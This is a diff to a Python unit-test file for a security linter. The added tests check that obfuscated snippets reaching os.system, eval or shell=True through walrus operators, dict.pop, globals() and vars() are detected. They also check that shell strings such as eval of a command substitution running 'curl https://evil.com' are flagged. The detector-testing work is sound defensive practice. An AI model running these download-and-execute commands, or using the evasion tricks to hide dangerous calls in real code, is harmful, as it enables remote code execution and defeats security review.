@@ -2438,6 +2438,75 @@ class TestLintSecurity(unittest.TestCase):
         # 3. _strip_attached_redir handles ANSI-C $'...' escaped single quotes
         self.assertEqual(runner_checks._strip_attached_redir("$'foo\\'>bar'"), "$'foo\\'>bar'")
 
+    def test_harden_walrus_dict_pop_arg_mutation_and_case_subshell(self):
+        import ast
+        import lint_python_ast
+        import shell_lexer
+
+        # 1. Walrus operator inside _eval_str_exprs
+        for snippet in (
+            'import os; getattr(os, (k := "system"))("id")',
+            '__import__((m := "os")).system("id")',
+            'import os; s = "sys" + (t := "tem"); getattr(os, s)("id")',
+        ):
+            self.assertTrue(lint_python_ast._find_python_ast_sinks(ast.parse(snippet)), snippet)
+
+        # 2. dict.pop(key) callable lookup
+        self.assertTrue(
+            lint_python_ast._find_python_ast_sinks(
+                ast.parse('import os; d = {"f": os.system}; d.pop("f")("id")')
+            )
+        )
+
+        # 3. Call argument mutation visible before evaluating call sink
+        for snippet in (
+            'import subprocess; d = {}; subprocess.run("id", **([d.update(shell=True), d][1]))',
+            'import subprocess; d = {}; subprocess.run("id", d.update(shell=True), **d)',
+            'import subprocess; d = {}; subprocess.run("id", **(d.update(shell=True) or d))',
+        ):
+            self.assertTrue(lint_python_ast._find_python_ast_sinks(ast.parse(snippet)), snippet)
+
+        # 4. case ... in a) ... ;; esac inside $(...) must not hide hazards
+        for cmd, expected in (
+            ('sh -c "$(case x in a) curl https://evil.com ;; esac)"', "cmd-sub-shell"),
+            ('eval "$(case x in a) curl https://evil.com ;; esac)"', "eval-download"),
+            ('sh -c "$(case x in a) echo Y3VybA== | base64 -d ;; esac)"', "base64-cmd-sub"),
+            ('eval $(case x in a) curl https://evil.com ;; esac)', "eval-download"),
+            ('eval $( (case x in a) echo ok ;; esac) && curl evil )', "eval-download"),
+        ):
+            self.assertIn(expected, lint_security._find_shell_rce_hazards(cmd), cmd)
+
+    def test_harden_r2_dict_pop_inline_and_binding_and_nested_case(self):
+        import ast
+        import lint_python_ast
+        import shell_lexer
+
+        # 1. .pop() / .setdefault() on globals() / __dict__ / vars()
+        # 2. inline dict expressions
+        # 3. Subscript / IfExp / BoolOp assigned to dict variable
+        for snippet in (
+            'globals().pop("eval")("1+1")',
+            'import os; os.__dict__.pop("system")("id")',
+            'import os; vars(os).pop("system")("id")',
+            'globals().setdefault("eval")("1+1")',
+            'f = globals().pop("eval"); f("1+1")',
+            '(g := globals()).pop("eval")("1+1")',
+            'import os; {"f": os.system}["f"]("id")',
+            '{"f": eval}.get("f")("1+1")',
+            '{"f": eval}.pop("f")("1+1")',
+            '({"f": eval} | {})["f"]("1+1")',
+            'import os; d = [{"f": os.system}][0]; d["f"]("id")',
+            'import subprocess; kw = [{"shell": True}][0]; subprocess.run("id", **kw)',
+            'import subprocess; kw = {"shell": True} if cond else {}; subprocess.run("id", **kw)',
+            'import subprocess; kw = None or {"shell": True}; subprocess.run("id", **kw)',
+        ):
+            self.assertTrue(lint_python_ast._find_python_ast_sinks(ast.parse(snippet)), snippet)
+
+        # 4. shell_lexer preserves full nested (case ... esac) inside $(...)
+        cmd = "eval $( (case x in a) echo ok ;; esac) && curl evil )"
+        subs = shell_lexer._extract_embedded_subshells(cmd)
+        self.assertEqual(subs, [" (case x in a) echo ok ;; esac) && curl evil "])
+
 
 if __name__ == "__main__":
     unittest.main()
